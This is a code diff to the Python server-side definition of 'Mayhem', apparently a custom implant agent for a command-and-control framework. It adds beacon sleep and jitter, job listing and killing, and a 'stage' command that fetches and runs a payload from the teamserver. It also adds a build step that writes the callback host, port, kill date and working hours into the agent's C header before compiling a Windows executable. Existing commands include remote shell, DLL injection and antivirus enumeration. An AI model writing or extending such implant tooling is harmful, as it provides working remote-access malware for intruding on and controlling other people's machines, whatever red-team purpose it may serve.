@@ -25,6 +25,16 @@ COMMAND_NET_ENUM       = 0x15A
 COMMAND_SHARES         = 0x15B
 COMMAND_LOGONS         = 0x15C
 COMMAND_AVENUM         = 0x15D
+COMMAND_SLEEP          = 0x15E
+COMMAND_JOBLIST        = 0x15F
+COMMAND_JOBKILL        = 0x160
+COMMAND_STAGE          = 0x161
+
+def _int_or(value, default):
+    try:
+        return int(str(value).strip())
+    except (TypeError, ValueError):
+        return default
 
 class MayhemShell(Command):
     Name        = "shell"
@@ -212,6 +222,73 @@ class MayhemExit(Command):
         packer.add_int(self.CommandId)
         return packer.get_buffer()
 
+class MayhemSleep(Command):
+    Name        = "sleep"
+    Description = "set beacon sleep delay and jitter"
+    Help        = "sleep [delay] [jitter]"
+    NeedAdmin   = False
+    Mitr        = []
+    Params      = [
+        CommandParam("delay", False, False),
+        CommandParam("jitter", False, True),
+    ]
+    CommandId   = COMMAND_SLEEP
+
+    def job_generate(self, arguments: dict) -> bytes:
+        packer = Packer()
+        packer.add_int(self.CommandId)
+        packer.add_int(_int_or(arguments.get("delay", ""), -1))
+        packer.add_int(_int_or(arguments.get("jitter", ""), -1))
+        return packer.get_buffer()
+
+class MayhemJobList(Command):
+    Name        = "joblist"
+    Description = "list active jobs"
+    Help        = "joblist"
+    NeedAdmin   = False
+    Mitr        = []
+    Params      = []
+    CommandId   = COMMAND_JOBLIST
+
+    def job_generate(self, arguments: dict) -> bytes:
+        packer = Packer()
+        packer.add_int(self.CommandId)
+        return packer.get_buffer()
+
+class MayhemJobKill(Command):
+    Name        = "jobkill"
+    Description = "kill an active job"
+    Help        = "jobkill [id]"
+    NeedAdmin   = False
+    Mitr        = []
+    Params      = [
+        CommandParam("id", False, False),
+    ]
+    CommandId   = COMMAND_JOBKILL
+
+    def job_generate(self, arguments: dict) -> bytes:
+        packer = Packer()
+        packer.add_int(self.CommandId)
+        packer.add_int(_int_or(arguments.get("id", ""), 0))
+        return packer.get_buffer()
+
+class MayhemStage(Command):
+    Name        = "stage"
+    Description = "fetch and run a payload from the teamserver"
+    Help        = "stage [path]"
+    NeedAdmin   = False
+    Mitr        = []
+    Params      = [
+        CommandParam("path", False, False),
+    ]
+    CommandId   = COMMAND_STAGE
+
+    def job_generate(self, arguments: dict) -> bytes:
+        packer = Packer()
+        packer.add_int(self.CommandId)
+        packer.add_data(arguments.get("path", ""))
+        return packer.get_buffer()
+
 class Mayhem(AgentType):
     Name = "Mayhem"
     Author = "me1n + Hera + Cushz"
@@ -220,11 +297,20 @@ class Mayhem(AgentType):
     MagicValue = 0x6D61796F   # 'mayo'
     Arch = ["x64"]
     Formats = [{"Name": "Windows Executable", "Extension": "exe"}]
-    BuildingConfig = {"Sleep": "10"}
+    BuildingConfig = {
+        "Host": "192.168.203.129",
+        "Port": "8080",
+        "Sleep": "10",
+        "Jitter": "0",
+        "KillDate": "0",
+        "WorkStart": "0",
+        "WorkEnd": "0",
+    }
     Commands = [
         MayhemShell(), MayhemUpload(), MayhemDownload(), MayhemProcList(),
         MayhemInjectDLL(), MayhemSysInfo(), MayhemWhoami(), MayhemNetEnum(),
         MayhemShares(), MayhemLogons(), MayhemAvEnum(), MayhemExit(),
+        MayhemSleep(), MayhemJobList(), MayhemJobKill(), MayhemStage(),
     ]
 
     #builds the payload that the client requests. For example, if you select exe paylaod from ui, this builds the exe for you.
@@ -234,6 +320,29 @@ class Mayhem(AgentType):
         self.builder_send_message( config[ 'ClientID' ], "Info", f"hello from service builder" )
         self.builder_send_message( config[ 'ClientID' ], "Info", f"Options Config: {config['Options']}" )
         self.builder_send_message( config[ 'ClientID' ], "Info", f"Agent Config: {config['Config']}" )
+
+        cfg = config.get( 'Config', {} ) or {}
+        if not isinstance( cfg, dict ):
+            cfg = {}
+        host = str( cfg.get( 'Host', '192.168.203.129' ) ).replace( '"', '' )
+        port = _int_or( cfg.get( 'Port', 8080 ), 8080 )
+        sleep = _int_or( cfg.get( 'Sleep', 10 ), 10 )
+        jitter = _int_or( cfg.get( 'Jitter', 0 ), 0 )
+        killdate = _int_or( cfg.get( 'KillDate', 0 ), 0 )
+        work_start = _int_or( cfg.get( 'WorkStart', 0 ), 0 )
+        work_end = _int_or( cfg.get( 'WorkEnd', 0 ), 0 )
+
+        with open( "Agent/Config.h", "w" ) as f:
+            f.write( "#ifndef CONFIG_H\n" )
+            f.write( "#define CONFIG_H\n\n" )
+            f.write( f'#define CONFIG_HOST              L"{host}"\n' )
+            f.write( f"#define CONFIG_PORT              {port}\n" )
+            f.write( f"#define CONFIG_SLEEP             {sleep}\n" )
+            f.write( f"#define CONFIG_JITTER            {jitter}\n" )
+            f.write( f"#define CONFIG_KILLDATE          {killdate}\n" )
+            f.write( f"#define CONFIG_WORK_START        {work_start}\n" )
+            f.write( f"#define CONFIG_WORK_END          {work_end}\n\n" )
+            f.write( "#endif\n" )
 
         rc = os.system("cd Agent && cmake . && make")
         if rc != 0:
